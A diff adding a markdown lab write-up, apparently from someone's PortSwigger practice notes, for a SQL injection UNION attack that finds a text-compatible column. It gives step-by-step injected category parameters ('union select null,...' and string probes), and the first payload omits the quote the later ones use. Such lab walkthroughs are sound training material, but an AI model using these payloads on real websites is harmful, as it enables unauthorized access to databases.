@@ -206,3 +206,45 @@
 
 
 ***
+
+
+# LAB - 8 
+## SQL injection UNION attack, finding a column containing text
+
+- About
+  - The results from the query is returned in the application's response, so we are using a UNION attack to retrieve data from other tables. 
+  - To construct such an attack, we first need to determine the number of columns returned by the query. 
+  - The lab will provide a random value that we need to make appear within the query results. 
+  - To solve the lab, we are performing a [SQL injection UNION](https://portswigger.net/web-security/sql-injection/union-attacks) attack that returns an additional row containing the value provided. 
+  - This technique helps us to determine which columns are compatible with string data.
+
+  - Make the database retrieve the string: `y4d3eF`
+
+**(a)** First we have to determine the number of columns of the category by using `NULL` values.
+
+  - `category=Pets+union+select+null,null,null--`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/21cb83dd-ee27-4c15-a6e9-702e2b11a73a)
+
+**(b)** Then we have to check which column contains string by replacing `null` with `a` for each column
+
+  - 1st : `category=Pets'+union+select+'a',null,null--`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/87fbef41-aa4a-43bb-b8a0-b46e35047e92)
+ 
+  - 2nd : `category=Pets'+union+select+null,'a',null--`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/72cbbe58-1ef4-48e4-a86f-45d270baf11f)
+
+  - 3rd : `category=Pets'+union+select+null,null,'a'--`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/65e18d2c-622e-4bf4-b4ac-10a1a4fd19e0)
+
+- From the above 3, we can observe that we got the 2nd column as string. So, we replace `a` with the desired string : `y4d3eF`
+
+![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/e6993286-b119-4039-aa23-b7ff6d1ac624)
+
+
+***
+
+
